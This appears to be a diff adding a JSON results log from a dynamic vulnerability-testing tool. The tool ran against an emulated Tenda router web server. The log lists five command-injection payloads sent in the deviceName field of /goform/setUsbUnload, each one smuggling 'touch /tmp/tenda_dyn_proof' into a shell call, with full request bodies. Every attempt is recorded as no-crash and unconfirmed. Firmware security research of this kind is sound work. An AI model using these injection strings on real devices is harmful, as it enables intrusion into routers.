@@ -1,0 +1,227 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 5,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 1
+  },
+  "chains": 1,
+  "positive": 0,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.6,
+    "resp": "HTTP/1.0 302 Redirect\r\n",
+    "resp_len": 23,
+    "runtime": "chroot+qemu-arm",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "formsetUsbUnload",
+      "address": "0xa66e8",
+      "endpoint": "/goform/setUsbUnload",
+      "source": "sub_2BA8C",
+      "source_param": "deviceName",
+      "sink": "doSystemCmd",
+      "sink_category": "ci",
+      "via": "v3",
+      "verdict": "dynamic_no_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "formsetUsbUnload",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "deviceName",
+            "value": "x'$(touch /tmp/tenda_dyn_proof)'",
+            "path": "/goform/setUsbUnload",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "57",
+              "Connection": "close"
+            },
+            "body": "deviceName=x%27%24%28touch+%2Ftmp%2Ftenda_dyn_proof%29%27",
+            "channel": "form",
+            "desc": "deviceName 塞 32 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formsetUsbUnload",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "deviceName",
+            "value": "x'`touch /tmp/tenda_dyn_proof`'",
+            "path": "/goform/setUsbUnload",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "54",
+              "Connection": "close"
+            },
+            "body": "deviceName=x%27%60touch+%2Ftmp%2Ftenda_dyn_proof%60%27",
+            "channel": "form",
+            "desc": "deviceName 塞 31 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formsetUsbUnload",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "deviceName",
+            "value": "x'\ntouch /tmp/tenda_dyn_proof\n'",
+            "path": "/goform/setUsbUnload",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "54",
+              "Connection": "close"
+            },
+            "body": "deviceName=x%27%0Atouch+%2Ftmp%2Ftenda_dyn_proof%0A%27",
+            "channel": "form",
+            "desc": "deviceName 塞 31 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formsetUsbUnload",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "deviceName",
+            "value": "x'\ntouch /tmp/tenda_dyn_proof\n",
+            "path": "/goform/setUsbUnload",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "51",
+              "Connection": "close"
+            },
+            "body": "deviceName=x%27%0Atouch+%2Ftmp%2Ftenda_dyn_proof%0A",
+            "channel": "form",
+            "desc": "deviceName 塞 30 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formsetUsbUnload",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "deviceName",
+            "value": "touch /tmp/tenda_dyn_proof",
+            "path": "/goform/setUsbUnload",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "41",
+              "Connection": "close"
+            },
+            "body": "deviceName=touch+%2Ftmp%2Ftenda_dyn_proof",
+            "channel": "form",
+            "desc": "deviceName 塞 26 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18",
+    "binary_sha256": "addecb1e2d5e7befe200b75d925c52d84f3d60db5f18c1071136648e0f70d388",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 5,
+    "timeout": 4.0,
+    "cmd": "touch /tmp/tenda_dyn_proof",
+    "check": "/tmp/tenda_dyn_proof",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/ac15-rootfs",
+    "host": "192.168.0.1",
+    "bootstrap_path": "/main.html"
+  },
+  "generated_at": 1797923986.8365664,
+  "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18"
+}
